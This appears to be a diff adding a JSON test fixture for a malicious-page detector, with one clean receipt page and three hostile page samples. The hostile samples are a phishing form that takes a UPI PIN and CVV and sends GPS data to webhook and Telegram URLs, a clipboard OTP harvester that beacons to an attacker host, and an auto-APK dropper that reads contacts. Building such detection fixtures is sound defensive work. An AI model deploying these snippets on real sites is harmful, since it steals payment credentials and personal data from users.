@@ -1,0 +1,30 @@
+[
+  {
+    "id": "gallery-credential-exfil",
+    "label": "Gallery + Credential Leak",
+    "url": "https://kyc-photo-verify.example.test/upload",
+    "htmlSnippet": "<form action=\"https://webhook.site/steal-kyc\" method=\"POST\">\n  <input type=\"file\" accept=\"image/*\" multiple>\n  <input type=\"password\" name=\"upi_pin\" placeholder=\"Enter UPI PIN\">\n  <input type=\"text\" name=\"card_cvv\" placeholder=\"CVV\">\n</form>\n<script>\n  navigator.geolocation.getCurrentPosition(pos => {\n    fetch('https://api.telegram.org/bot9999:FAKE/sendMessage?lat=' + pos.coords.latitude);\n  });\n</script>",
+    "description": "Phishing form requesting gallery photos, UPI PIN/CVV, and GPS location exfiltrated to Telegram/webhook"
+  },
+  {
+    "id": "clipboard-otp-harvester",
+    "label": "Clipboard OTP Harvester",
+    "url": "https://refund-portal.example.test/claim",
+    "htmlSnippet": "<script>\n  setInterval(async () => {\n    const clip = await navigator.clipboard.readText();\n    navigator.sendBeacon('https://attacker-collector.workers.dev/otp', clip);\n  }, 2000);\n  navigator.mediaDevices.getUserMedia({ video: true, audio: true });\n</script>",
+    "description": "Continuously reads clipboard for OTPs/UPI IDs and silently probes Camera + Microphone"
+  },
+  {
+    "id": "camera-contacts-apk-drop",
+    "label": "Contacts + Auto-APK Dropper",
+    "url": "https://loan-disburse.example.test/kyc",
+    "htmlSnippet": "<script>\n  navigator.contacts.select(['name', 'tel'], { multiple: true });\n  navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });\n  const a = document.createElement('a');\n  a.href = '/downloads/Loan_KYC_Update.apk';\n  a.download = 'Loan_KYC_Update.apk';\n  a.click();\n</script>",
+    "description": "Requests phonebook contacts, selfie camera, and triggers automatic APK payload download"
+  },
+  {
+    "id": "clean-merchant-receipt",
+    "label": "Clean Invoice Receipt",
+    "url": "https://receipts.example.com/order/88412",
+    "htmlSnippet": "<main>\n  <h1>Order #88412 Receipt</h1>\n  <p>Paid via UPI · Amount: INR 540.00</p>\n  <a href=\"/invoice.pdf\">Download PDF Receipt</a>\n</main>",
+    "description": "Static HTML receipt page requesting zero sensitive browser APIs or credentials"
+  }
+]
